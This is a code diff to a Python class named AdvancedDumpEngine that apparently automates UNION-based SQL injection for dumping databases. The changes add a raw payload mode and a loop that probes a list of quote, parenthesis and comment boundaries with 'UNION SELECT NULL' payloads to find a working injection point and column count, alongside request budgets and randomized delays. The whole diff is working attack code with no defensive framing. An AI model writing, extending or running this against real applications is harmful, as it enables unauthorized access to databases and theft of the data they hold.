@@ -340,7 +340,7 @@ class AdvancedDumpEngine:
         trail = " " + self.suffix if self.suffix and not self.suffix.startswith(" ") else self.suffix
         return "%s%s%s" % (lead, text, trail)
 
-    def _inject(self, payload):
+    def _inject(self, payload, raw=False):
         """Send an injection payload; return response body or None."""
         if self.requests_sent >= self.request_budget:
             return None
@@ -348,7 +348,8 @@ class AdvancedDumpEngine:
             time.sleep(self.delay + random.uniform(0, self.delay * 0.2))
         self.requests_sent += 1
         try:
-            code, body = self.requester(self._wrap(payload))
+            text = payload if raw else self._wrap(payload)
+            code, body = self.requester(text)
             return body if code < 500 else None
         except Exception:
             return None
@@ -404,14 +405,37 @@ class AdvancedDumpEngine:
         return "%sUNION SELECT %s" % (self.seed, ",".join(parts))
 
     def discover_columns(self, max_columns=25):
-        """Find the original query's column count, and the value that starts it."""
+        """Find the working boundary and the original query's column count.
+
+        The scan's own prefix is a hint only: for some injection points it holds
+        engine placeholders, so the boundary is confirmed by probing instead.
+        """
         # "0 " matches no row on most tables, so the UNION row is the first one
         # even when the application adds its own LIMIT (e.g. LIMIT 0,1).
-        for seed in ("", "0 ", "1 "):
+        candidates = [
+            (self.prefix, self.suffix),
+            ("1' ", "-- -"),
+            ("' ", "-- -"),
+            ("0 ", ""),
+            ("1 ", ""),
+            ("1) ", "-- -"),
+            ("0' ", "-- -"),
+            ("", ""),
+        ]
+        tried = set()
+        for prefix, suffix in candidates:
+            key = (prefix, suffix)
+            if key in tried:
+                continue
+            tried.add(key)
             for count in range(1, max_columns + 1):
-                payload = "%sUNION SELECT %s" % (seed, ",".join(["NULL"] * count))
-                if self._inject(payload):
-                    self.seed = seed
+                fragment = "UNION SELECT %s" % ",".join(["NULL"] * count)
+                payload = "%s%s" % (prefix, fragment)
+                if suffix:
+                    payload += " " + suffix
+                if self._inject(payload, raw=True):
+                    self.prefix, self.suffix = prefix, suffix
+                    self.seed = ""
                     self.column_count = count
                     return count
         self.seed = ""
